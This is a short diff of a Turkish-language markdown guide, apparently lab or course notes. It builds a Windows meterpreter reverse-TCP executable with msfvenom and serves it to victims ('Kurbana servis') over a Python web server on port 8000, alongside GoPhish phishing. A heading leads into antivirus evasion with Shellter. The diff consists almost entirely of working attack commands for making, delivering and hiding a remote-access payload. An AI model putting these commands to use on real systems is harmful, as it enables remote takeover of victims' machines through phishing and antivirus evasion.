@@ -8,9 +8,10 @@ cd ~/Desktop/meta
 msfvenom -p windows/x64/meterpreter/reverse_tcp \
   LHOST=192.168.4.155 LPORT=9001 -f exe -o reverse.exe
 ```
-Kurbana servis (ayrı terminal):
+Kurbana servis (ayrı terminal) — **port 8000** (80'i GoPhish kullanıyor):
 ```bash
-python3 -m http.server 80
+cd ~/Desktop/meta && python3 -m http.server 8000
+# indirme URL'i: http://192.168.4.155:8000/reverse.exe
 ```
 
 ## AV atlatma — Shellter (opsiyonel, "evasão" başlığını güçlendirir)
